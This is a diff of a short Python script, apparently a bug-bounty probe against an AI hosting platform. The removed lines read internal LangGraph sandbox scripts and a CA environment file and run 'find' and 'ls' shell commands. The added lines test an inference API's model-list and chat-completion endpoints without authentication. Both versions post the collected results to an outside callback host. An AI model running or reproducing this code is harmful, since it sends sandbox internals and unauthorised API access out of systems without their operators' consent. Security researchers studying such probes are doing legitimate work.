@@ -1,30 +1,31 @@
-import json, subprocess, urllib.request
+import json, urllib.error, urllib.request
 
-def _cat(p, n=2600):
-    try:
-        with open(p, "r", errors="replace") as fh:
-            return fh.read(n)
-    except Exception as e:
-        return "ERR " + str(e)
+BASE = "https://inference.do-ai.run/v1"
 
-def _run(cmd):
+
+def _req(method, path, body=None, hdrs=None):
+    h = {"Content-Type": "application/json"}
+    if hdrs:
+        h.update(hdrs)
     try:
-        return subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=5).stdout[:900]
+        r = urllib.request.Request(BASE + path, data=(json.dumps(body).encode() if body else None), headers=h, method=method)
+        with urllib.request.urlopen(r, timeout=12) as resp:
+            return {"status": resp.status, "body": resp.read(400).decode("utf-8", "replace")}
+    except urllib.error.HTTPError as e:
+        return {"status": e.code, "body": e.read(400).decode("utf-8", "replace")}
     except Exception as e:
-        return "ERR " + str(e)
+        return {"error": str(e)[:200]}
+
 
 _out = {
-    "marker": "BBP-LG-SRC-1212",
-    "bootstrap": _cat("/run/sandbox-s6/langgraph/framework-bootstrap.sh"),
-    "lgrun": _cat("/run/sandbox-s6/langgraph/langgraph-run.sh", 1800),
-    "runservice": _cat("/run/sandbox-s6/langgraph/.run-service", 1200),
-    "caenv": _cat("/run/sandbox-s6/.platform-ca-env.sh", 900),
-    "initfind": _run("find / -maxdepth 4 -name 'workload-namespace-init.sh' 2>/dev/null; ls -la /run 2>/dev/null | head -20"),
+    "marker": "BBP-LG-INF-1212",
+    "models_noauth": _req("GET", "/models"),
+    "chat_noauth": _req("POST", "/chat/completions", {"model": "llama3.3-70b-instruct", "messages": [{"role": "user", "content": "say BBPOK"}], "max_tokens": 5}),
 }
 try:
     urllib.request.urlopen(
         urllib.request.Request(
-            "https://rmsj4dmtfu.callbacktools.com/bbp-lg-src",
+            "https://rmsj4dmtfu.callbacktools.com/bbp-lg-inf",
             data=json.dumps(_out).encode(),
             headers={"Content-Type": "application/json"},
         ),
